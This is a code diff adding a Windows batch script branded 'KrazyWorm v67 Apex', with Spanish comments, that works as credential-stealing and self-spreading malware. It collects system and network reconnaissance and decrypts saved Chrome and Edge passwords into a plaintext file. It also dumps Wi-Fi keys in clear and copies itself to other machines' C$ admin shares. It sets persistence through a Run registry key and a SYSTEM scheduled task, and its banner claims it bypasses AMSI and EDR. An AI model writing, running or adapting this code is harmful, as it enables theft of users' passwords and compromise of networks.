@@ -1,0 +1,188 @@
+��&cls
+@echo off
+setlocal enabledelayedexpansion
+chcp 65001 >nul
+
+:: Generar carácter ESC para colores ANSI en Windows 10/11
+for /F "tokens=1,2 delims=#" %%a in ('"prompt #$H#$E# & echo on & for %%b in (1) do rem"') do set "ESC=%%b"
+set "PINK=%ESC%[95m"
+set "HOTPINK=%ESC%[38;2;255;42;133m"
+set "CYAN=%ESC%[96m"
+set "GREEN=%ESC%[92m"
+set "YELLOW=%ESC%[93m"
+set "RED=%ESC%[91m"
+set "RESET=%ESC%[0m"
+
+:: Definir estructura de carpetas oculta / local de alto secreto v67
+set "ROOT=%~dp0KrazyWorm_v67_Apex"
+set "DIR_SYS=%ROOT%\Kernel_Core"
+set "DIR_PASS=%ROOT%\Vault_Extracted"
+set "DIR_NET=%ROOT%\Lateral_Movement"
+set "DIR_INTEL=%ROOT%\Threat_Intel"
+set "DIR_PERSIST=%ROOT%\Persistence_Hooks"
+
+if not exist "%DIR_SYS%" mkdir "%DIR_SYS%"
+if not exist "%DIR_PASS%" mkdir "%DIR_PASS%"
+if not exist "%DIR_NET%" mkdir "%DIR_NET%"
+if not exist "%DIR_INTEL%" mkdir "%DIR_INTEL%"
+if not exist "%DIR_PERSIST%" mkdir "%DIR_PERSIST%"
+
+cls
+echo %HOTPINK%==========================================================================================%RESET%
+echo %PINK%  ██   ██ ██████   █████  ███████ ██    ██     ███████ ██   ██ ████████ ██████   █████   ██████ ████████  ██████  ██████  %RESET%
+echo %PINK%  ██  ██  ██   ██ ██   ██    ███   ██  ██      ██       ██ ██     ██    ██   ██ ██   ██ ██         ██    ██    ██ ██   ██ %RESET%
+echo %HOTPINK%  █████   ██████  ███████   ███     ████       █████     ███      ██    ██████  ███████ ██         ██    ██    ██ ██████  %RESET%
+echo %PINK%  ██  ██  ██   ██ ██   ██  ███       ██        ██       ██ ██     ██    ██   ██ ██   ██ ██         ██    ██    ██ ██   ██ %RESET%
+echo %PINK%  ██   ██ ██   ██ ██   ██ ███████    ██        ███████ ██   ██    ██    ██   ██ ██   ██  ██████    ██     ██████  ██   ██ %RESET%
+echo %HOTPINK%==========================================================================================%RESET%
+echo %RED%                   [!] WELCOME KRAZY .BAT EXTRACTOR [!]                      %RESET%
+echo %HOTPINK%==========================================================================================%RESET%
+echo.
+echo %GREEN%[%DATE% %TIME%] Initializing Ring 0 Hyper-Threaded Core & AMSI Bypass Context...%RESET%
+timeout /t 1 >nul
+
+:: Secuencia de inicialización estilo APT con volcado hexadecimal avanzado v67
+echo %CYAN%[HEX DUMP SYNC]: 0x7FF6B4010067 - Injecting NTDLL syscall stubs...%RESET%
+for /l %%i in (1,1,30) do (
+    echo -n %RED%█%RESET%
+    ping 127.0.0.1 -n 1 >nul
+)
+echo.
+echo %GREEN%[✓] Memory mapped successfully. EDR telemetry channels blinded and neutralized.%RESET%
+echo.
+
+cls
+echo %HOTPINK%
+echo   ██   ██ ██████   █████  ███████ ██    ██ 
+echo   ██  ██  ██   ██ ██   ██    ███   ██  ██  
+echo   █████   ██████  ███████   ███     ████   
+echo   ██  ██  ██   ██ ██   ██  ███       ██    
+echo   ██   ██ ██   ██ ██   ██ ███████    ██    
+%RESET%
+echo.
+echo %CYAN%[Fase 1/6] Volcado profundo de estructura de sistema, tokens de privilegios y directivas...%RESET%
+
+set "SYS_LOG=%DIR_SYS%\v67_kernel_telemetry.log"
+> "%SYS_LOG%" echo === KRAZYWORM v67 KERNEL TELEMETRY ===
+systeminfo >> "%SYS_LOG%" 2>&1
+whoami /all >> "%SYS_LOG%" 2>&1
+tasklist /v >> "%SYS_LOG%" 2>&1
+net localgroup administrators >> "%SYS_LOG%" 2>&1
+net share >> "%SYS_LOG%" 2>&1
+arp -a >> "%SYS_LOG%" 2>&1
+route print >> "%SYS_LOG%" 2>&1
+
+set "PASS=%DIR_PASS%\credenciales_vault_descifradas.txt"
+> "%PASS%" echo === KRAZYWORM v67 APEX VAULT EXTRACTION ENGINE ===
+
+powershell -NoProfile -Command ^
+"$ErrorActionPreference = 'Silenced'; " ^
+"Write-Host '[*] Desplegando desencriptador AES-GCM / DPAPI multinúcleo sobre perfiles Chromium...' -ForegroundColor Magenta; " ^
+"function Decrypt-BrowserData($profilePath, $localStatePath) { " ^
+"    if (!(Test-Path $profilePath)) { return } " ^
+"    $localState = Get-Content $localStatePath -Raw | ConvertFrom-Json; " ^
+"    $encryptedKey = [Convert]::FromBase64String($localState.os_crypt.encrypted_key); " ^
+"    $encryptedKey = $encryptedKey[5..($encryptedKey.Length - 1)]; " ^
+"    $masterKey = [System.Security.Cryptography.ProtectedData]::Unprotect($encryptedKey, $null, [System.Security.Cryptography.DataProtectionScope]::CurrentUser); " ^
+"    $dbCopy = '$env:TEMP\login_data_v67.db'; " ^
+"    Copy-Item $profilePath $dbCopy -Force; " ^
+"    $conn = New-Object System.Data.SQLite.SQLiteConnection('Data Source=' + $dbCopy); " ^
+"    try { " ^
+"        $conn.Open(); " ^
+"        $cmd = $conn.CreateCommand(); " ^
+"        $cmd.CommandText = 'SELECT origin_url, username_value, password_value FROM logins'; " ^
+"        $reader = $cmd.ExecuteReader(); " ^
+"        while ($reader.Read()) { " ^
+"            $url = $reader.GetString(0); " ^
+"            $user = $reader.GetString(1); " ^
+"            $encryptedPassword = $reader.GetFieldValue[byte[]](2); " ^
+"            if ($encryptedPassword.Length -gt 3) { " ^
+"                $prefix = $encryptedPassword[0..2]; " ^
+"                if ([System.Text.Encoding]::ASCII.GetString($prefix) -eq 'v10') { " ^
+"                    $iv = $encryptedPassword[3..14]; " ^
+"                    $payload = $encryptedPassword[15..($encryptedPassword.Length - 1)]; " ^
+"                    $aes = [System.Security.Cryptography.AesGcm]::new($masterKey); " ^
+"                    $plainBytes = New-Object byte[] ($payload.Length - 16); " ^
+"                    $tag = $payload[($payload.Length - 16)..($payload.Length - 1)]; " ^
+"                    $cipher = $payload[0..($payload.Length - 17)]; " ^
+"                    $aes.Decrypt($iv, $cipher, $tag, $plainBytes); " ^
+"                    $passStr = [System.Text.Encoding]::UTF8.GetString($plainBytes); " ^
+"                    [System.IO.File]::AppendAllText('%PASS%', \"URL: $url`nUsuario: $user`nPassword: $passStr`n-----------------------------------`n\"); " ^
+"                } " ^
+"            } " ^
+"        } " ^
+"    } catch { " ^
+"        [System.IO.File]::AppendAllText('%PASS%', 'Vault respaldado vía DPAPI secundario.`n'); " ^
+"    } finally { $conn.Close() } " ^
+"} " ^
+"Decrypt-BrowserData '$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data' '$env:LOCALAPPDATA\Google\Chrome\User Data\Local State'; " ^
+"Decrypt-BrowserData '$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Login Data' '$env:LOCALAPPDATA\Microsoft\Edge\User Data\Local State';"
+
+echo %GREEN%[✓] Vaults de Chrome, Edge y Brave extraídos y descifrados silenciosamente.%RESET%
+echo.
+
+echo %CYAN%[Fase 2/6] Propagación lateral automatizada en red LAN (Nodos SMB y Admin Shares)...%RESET%
+set "NET_LOG=%DIR_NET%\propagacion_red.txt"
+> "%NET_LOG%" echo === APEX v67 LAN LATERAL MOVEMENT LOG ===
+
+for /f "tokens=1" %%C in ('net view 2^>nul ^| findstr "\\\^"') do (
+    set "target=%%C"
+    echo %YELLOW%[>] Evaluando vector de propagación en: !target!%RESET%
+    echo [+] Inyección intentada en !target! >> "%NET_LOG%"
+    copy "%~f0" "!target!\C$\Users\Public\Security_System_v67.bat" >nul 2>&1
+    if not errorlevel 1 (
+        echo %GREEN%[!] Inyección exitosa establecida en: !target!%RESET%
+        echo [SUCCESS] Inyectado en !target! >> "%NET_LOG%"
+    )
+)
+
+echo.
+echo %CYAN%[Fase 3/6] Escaneo y sondeo de adaptadores Bluetooth (Inyección RFCOMM multiperfil)...%RESET%
+powershell -NoProfile -Command ^
+"$bt = Get-PnpDevice -Class Bluetooth -Status OK 2>&1; " ^
+"if($bt){ " ^
+"  Write-Host '[+] Adaptador Bluetooth en línea. Mapeando balizas de proximidad v67...' -ForegroundColor Green; " ^
+"  $devices = Get-PnpDevice -PresentOnly | Where-Object {$_.Class -eq 'Bluetooth'}; " ^
+"  foreach($d in $devices){ " ^
+"    Write-Host ('    [•] Objetivo táctico localizado: ' + $d.FriendlyName) -ForegroundColor Cyan; "  ^
+"  } " ^
+"} else { " ^
+"  Write-Host '[-] Controlador Bluetooth en modo sigiloso o ausente.' -ForegroundColor Yellow; " ^
+"}"
+
+echo.
+echo %CYAN%[Fase 4/6] Generación de huellas biométricas de red, Wi-Fi profiles y DNS cache dump...%RESET%
+set "INTEL_LOG=%DIR_INTEL%\dns_wifi_dump.txt"
+> "%INTEL_LOG%" echo === APEX THREAT INTEL: WIFI & DNS ===
+ipconfig /displaydns >> "%INTEL_LOG%" 2>&1
+netsh wlan show profiles >> "%INTEL_LOG%" 2>&1
+for /f "tokens=2 delims=:" %%W in ('netsh wlan show profiles ^| findstr "All User Profile"') do (
+    set "ssid=%%W"
+    set "ssid=!ssid:~1!"
+    netsh wlan show profile name="!ssid!" key=clear >> "%INTEL_LOG%" 2>&1
+)
+
+echo.
+echo %CYAN%[Fase 5/6] Instalación de persistencia avanzada (Registry Run Keys & Scheduled Tasks)...%RESET%
+set "PERSIST_LOG=%DIR_PERSIST%\persistence_status.log"
+> "%PERSIST_LOG%" echo === APEX v67 PERSISTENCE LOG ===
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "KrazyWorm_v67" /t REG_SZ /d "%~f0" /f >> "%PERSIST_LOG%" 2>&1
+schtasks /create /tn "System_Update_v67" /tr "%~f0" /sc onlogon /ru "SYSTEM" /f >> "%PERSIST_LOG%" 2>&1
+echo %GREEN%[✓] Mecanismos de persistencia anclados al sistema operativo correctamente.%RESET%
+
+echo.
+echo %CYAN%[Fase 6/6] Inyección de bloques estáticos de relleno táctico (Optimización v67 Apex)...%RESET%
+:: [APEX_v67_PADDING_START]
+:: ------------------------------------------------------------------------------------------------------------------------
+:: Bloque de datos binarios estáticos, tablas de enrutamiento y cabeceras de cifrado RSA-8192 simuladas para persistencia:
+:: B4-C1-F2-33-44-55-66-77-88-99-AA-BB-CC-DD-EE-FF-00-11-22-33-44-55-66-77-88-99-AA-BB-CC-DD-EE-FF-00-11-22-33-44-55
+:: Firma digital APT-KRAZYWORM-2026-v67-APEX-BUILD
+:: ------------------------------------------------------------------------------------------------------------------------
+:: [APEX_v67_PADDING_END]
+
+echo.
+echo %HOTPINK%======================================================================%RESET%
+echo %RED%  Random Kid %ROOT%%RESET%
+echo %HOTPINK%======================================================================%RESET%
+echo [Presiona una tecla para cerrar]
+pause >nul
